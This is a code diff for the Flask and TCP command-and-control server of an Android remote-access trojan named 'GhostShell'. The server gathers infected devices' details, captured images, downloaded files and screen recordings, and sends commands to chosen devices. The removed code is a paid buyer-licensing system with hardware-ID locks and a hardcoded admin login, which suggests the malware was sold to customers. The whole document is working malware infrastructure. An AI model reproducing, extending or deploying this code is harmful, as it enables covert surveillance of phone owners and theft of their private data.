@@ -4,12 +4,8 @@ import threading
 import base64
 import os
 import time
-import sqlite3
-import psycopg2
-import psycopg2.extras
 from datetime import datetime, timedelta
-from flask import Flask, request, jsonify, render_template, send_from_directory, redirect, url_for, session
-from werkzeug.utils import secure_filename
+from flask import Flask, request, jsonify, render_template, send_from_directory
 
 app = Flask(__name__)
 app.secret_key = 'GHOSTSHELL_SECRET_KEY_999'
@@ -19,83 +15,10 @@ server_logs = []
 file_transfers = {}
 lock = threading.Lock()
 
-DATABASE_URL = os.environ.get('DATABASE_URL')
-
-def get_db():
-    if DATABASE_URL:
-        conn = psycopg2.connect(DATABASE_URL, sslmode='require')
-        return conn
-    else:
-        conn = sqlite3.connect('ghostshell.db')
-        return conn
-
-def init_db():
-    try:
-        conn = get_db()
-        cur = conn.cursor()
-        if DATABASE_URL:
-            query = '''
-                CREATE TABLE IF NOT EXISTS buyers (
-                    id SERIAL PRIMARY KEY,
-                    uid TEXT UNIQUE NOT NULL,
-                    locked_hwid TEXT DEFAULT NULL,
-                    expiry_date TIMESTAMP NOT NULL,
-                    created_at TIMESTAMP DEFAULT CURRENT_TIMESTAMP
-                )
-            '''
-        else:
-            query = '''
-                CREATE TABLE IF NOT EXISTS buyers (
-                    id INTEGER PRIMARY KEY AUTOINCREMENT,
-                    uid TEXT UNIQUE NOT NULL,
-                    locked_hwid TEXT DEFAULT NULL,
-                    expiry_date TIMESTAMP NOT NULL,
-                    created_at TIMESTAMP DEFAULT CURRENT_TIMESTAMP
-                )
-            '''
-        cur.execute(query)
-        conn.commit()
-        cur.close()
-        conn.close()
-        print("[DB] Database initialized successfully.")
-    except Exception as e:
-        print(f"[DB ERROR] Failed to initialize DB: {e}")
-
 # Folder initialization
 DIRS = ['captured_images', 'device_downloads', 'screen_recordings']
 for d in DIRS:
     if not os.path.exists(d): os.makedirs(d)
-
-def fetch_all_as_dict(cursor):
-    if not cursor.description: return []
-    columns = [column[0] for column in cursor.description]
-    return [dict(zip(columns, row)) for row in cursor.fetchall()]
-
-def fetch_one_as_dict(cursor):
-    row = cursor.fetchone()
-    if not row or not cursor.description: return None
-    columns = [column[0] for column in cursor.description]
-    return dict(zip(columns, row))
-
-def db_query(query, params=(), fetchone=False, fetchall=False, commit=False):
-    conn = get_db()
-    cur = conn.cursor()
-    try:
-        if not DATABASE_URL:
-            query = query.replace('%s', '?')
-        cur.execute(query, params)
-        if commit:
-            conn.commit()
-        if fetchone:
-            res = fetch_one_as_dict(cur)
-        elif fetchall:
-            res = fetch_all_as_dict(cur)
-        else:
-            res = None
-        return res
-    finally:
-        cur.close()
-        conn.close()
 
 def add_log(msg):
     t = time.strftime("%H:%M:%S")
@@ -179,7 +102,7 @@ def client_handler(conn, addr):
 def tcp_server():
     s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
     s.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
-    s.bind(('0.0.0.0', 7777))
+    s.bind(('0.0.0.0', 8888))
     s.listen(20)
     add_log("TCP Engine Active on Port 8888")
     while True:
@@ -187,108 +110,19 @@ def tcp_server():
         threading.Thread(target=client_handler, args=(c, a), daemon=True).start()
 
 @app.route('/')
-def index(): return render_template('index.html')
+def index():
+    return render_template('dashboard.html')
 
 @app.route('/dashboard')
-def dashboard(): return render_template('dashboard.html')
-
-@app.route('/admin')
-def admin_login_page():
-    if session.get('is_admin'): return redirect(url_for('admin_dashboard'))
-    return render_template('admin.html', view='login')
-
-@app.route('/admin/dashboard')
-def admin_dashboard():
-    if not session.get('is_admin'): return redirect(url_for('admin_login_page'))
-    try:
-        users = db_query('SELECT * FROM buyers ORDER BY created_at DESC', fetchall=True) or []
-    except Exception as e:
-        users = []
-        add_log(f"Error fetching users: {e}")
-    return render_template('admin.html', view='dashboard', users=users)
-
-@app.route('/api/buyer/login', methods=['POST'])
-def buyer_login():
-    data = request.json or {}
-    uid, hwid = data.get('uid', '').strip(), data.get('hwid', '').strip()
-    if not uid:
-        return jsonify({"status": "error", "message": "UID REQUIRED"}), 400
-    try:
-        user = db_query('SELECT * FROM buyers WHERE uid = %s', (uid,), fetchone=True)
-        if not user:
-            return jsonify({"status": "error", "message": "UID NOT REGISTERED"}), 401
-        expiry = user['expiry_date']
-        if isinstance(expiry, str):
-            try: expiry = datetime.strptime(expiry, '%Y-%m-%d %H:%M:%S')
-            except: expiry = datetime.strptime(expiry.split('.')[0], '%Y-%m-%d %H:%M:%S')
-        if expiry < datetime.now():
-            return jsonify({"status": "error", "message": "ACCOUNT EXPIRED"}), 403
-        if user['locked_hwid'] is None:
-            db_query('UPDATE buyers SET locked_hwid = %s WHERE uid = %s', (hwid, uid), commit=True)
-        elif user['locked_hwid'] != hwid:
-            return jsonify({"status": "error", "message": "LOCKED TO ANOTHER DEVICE"}), 403
-        return jsonify({"status": "ok"})
-    except Exception as e:
-        return jsonify({"status": "error", "message": str(e)}), 500
-
-@app.route('/api/admin/login', methods=['POST'])
-def admin_login():
-    data = request.json or {}
-    if data.get('u') == 'ghostshell' and data.get('p') == 'ghostshell10':
-        session['is_admin'] = True
-        return jsonify({"status": "ok"})
-    return jsonify({"status": "fail"}), 401
-
-@app.route('/api/admin/logout')
-def admin_logout():
-    session.pop('is_admin', None); return redirect(url_for('admin_login_page'))
-
-@app.route('/api/admin/create_user', methods=['POST'])
-def create_user():
-    if not session.get('is_admin'): return jsonify({"status": "fail"}), 403
-    data = request.json or {}
-    uid = data.get('uid', '').strip()
-    if not uid:
-        return jsonify({"status": "error", "message": "UID CANNOT BE EMPTY"}), 400
-    days = int(data.get('days', 30))
-    expiry = datetime.now() + timedelta(days=days)
-    try:
-        db_query('INSERT INTO buyers (uid, expiry_date) VALUES (%s, %s)', (uid, expiry), commit=True)
-        return jsonify({"status": "ok"})
-    except Exception as e:
-        err_msg = str(e)
-        if "UNIQUE" in err_msg.upper() or "DUPLICATE" in err_msg.upper():
-            return jsonify({"status": "error", "message": f"UID '{uid}' already exists."}), 400
-        return jsonify({"status": "error", "message": f"Database error: {err_msg}"}), 400
-
-@app.route('/api/admin/reset_hwid', methods=['POST'])
-def reset_hwid():
-    if not session.get('is_admin'): return jsonify({"status": "fail"}), 403
-    uid = request.json.get('uid')
-    try:
-        db_query('UPDATE buyers SET locked_hwid = NULL WHERE uid = %s', (uid,), commit=True)
-        return jsonify({"status": "ok"})
-    except Exception as e:
-        return jsonify({"status": "error", "message": str(e)}), 400
-
-@app.route('/api/admin/delete_user', methods=['POST'])
-def delete_user():
-    if not session.get('is_admin'): return jsonify({"status": "fail"}), 403
-    uid = request.json.get('uid')
-    try:
-        db_query('DELETE FROM buyers WHERE uid = %s', (uid,), commit=True)
-        return jsonify({"status": "ok"})
-    except Exception as e:
-        return jsonify({"status": "error", "message": str(e)}), 400
+def dashboard():
+    return render_template('dashboard.html')
 
 @app.route('/api/status')
 def get_status():
-    owner_filter = request.args.get('owner')
     with lock:
         devs = []
         for k, v in clients.items():
             info = v['data']['info']
-            if owner_filter and info.get('Owner') != owner_filter: continue
             devs.append({
                 'id': k, 'model': info.get('Model', '?'), 'man': info.get('Manufacturer', '?'),
                 'ver': info.get('AndroidVersion', '?'), 'cnt': info.get('Country', 'Unknown'),
@@ -302,7 +136,7 @@ def get_data(cid):
 
 @app.route('/api/command', methods=['POST'])
 def send_cmd():
-    r = request.json
+    r = request.json or {}
     cid, cmd = r.get('client_id'), r.get('cmd')
     with lock:
         if cid in clients:
@@ -317,6 +151,5 @@ def send_cmd():
 def serve_img(f): return send_from_directory('captured_images', f)
 
 if __name__ == '__main__':
-    init_db()
     threading.Thread(target=tcp_server, daemon=True).start()
     app.run(host='0.0.0.0', port=int(os.environ.get("PORT", 8080)))
